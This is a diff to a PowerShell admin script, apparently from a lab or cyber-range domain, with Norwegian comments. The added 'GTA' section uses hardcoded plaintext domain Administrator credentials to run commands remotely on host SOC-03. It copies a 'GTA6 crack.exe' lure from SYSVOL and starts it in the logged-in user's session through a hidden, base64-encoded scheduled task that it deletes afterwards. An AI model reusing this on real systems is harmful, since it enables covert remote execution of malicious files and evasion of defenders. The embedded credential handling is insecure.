@@ -230,3 +230,41 @@ $pass = ConvertTo-SecureString "Superhemmelig123!" -AsPlainText -Force
 $cred = New-Object System.Management.Automation.PSCredential ($user, $pass)
 
 Invoke-Command -ComputerName $clients -ScriptBlock { gpupdate /force } -Credential $cred -ThrottleLimit 32
+
+
+GTA:
+$user = "NVIDIA\Administrator"
+$pass = ConvertTo-SecureString "Superhemmelig123!" -AsPlainText -Force
+$cred = New-Object System.Management.Automation.PSCredential ($user, $pass)
+
+Invoke-Command -ComputerName "SOC-03" -Credential $cred -ScriptBlock {
+    param($cred)
+
+    # Map drive midlertidig med credentials (løser double-hop)
+    $null = New-PSDrive -Name "SYSVOL" -PSProvider FileSystem -Root "\\kingslanding.corp.nvidia.test\SYSVOL" -Credential $cred
+
+    # Kopier
+    Copy-Item -Recurse -Path "SYSVOL:\freeGTA" -Destination "C:\freeGTA\" -Force
+
+    # Fjern drive igjen
+    Remove-PSDrive -Name "SYSVOL" -Force
+
+    # Resten av koden din (scheduled task)
+    $loggedInUser = (Get-CimInstance -ClassName Win32_ComputerSystem).UserName
+    if ($loggedInUser) {
+        $userScript = {
+            $proc = Start-Process 'C:\freeGTA\GTA6 crack\GTA6 crack.exe' -PassThru
+            Start-Sleep -Milliseconds 800
+            $wshell = New-Object -ComObject WScript.Shell
+            $wshell.AppActivate($proc.Id) | Out-Null
+        }
+        $encoded = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($userScript.ToString()))
+        $action    = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-NoProfile -WindowStyle Hidden -EncodedCommand $encoded"
+        $principal = New-ScheduledTaskPrincipal -UserId $loggedInUser -LogonType Interactive
+        
+        Register-ScheduledTask -TaskName "RunInUserSession" -Action $action -Principal $principal -Force | Out-Null
+        Start-ScheduledTask -TaskName "RunInUserSession"
+        Start-Sleep -Seconds 2
+        Unregister-ScheduledTask -TaskName "RunInUserSession" -Confirm:$false
+    }
+} -ArgumentList $cred
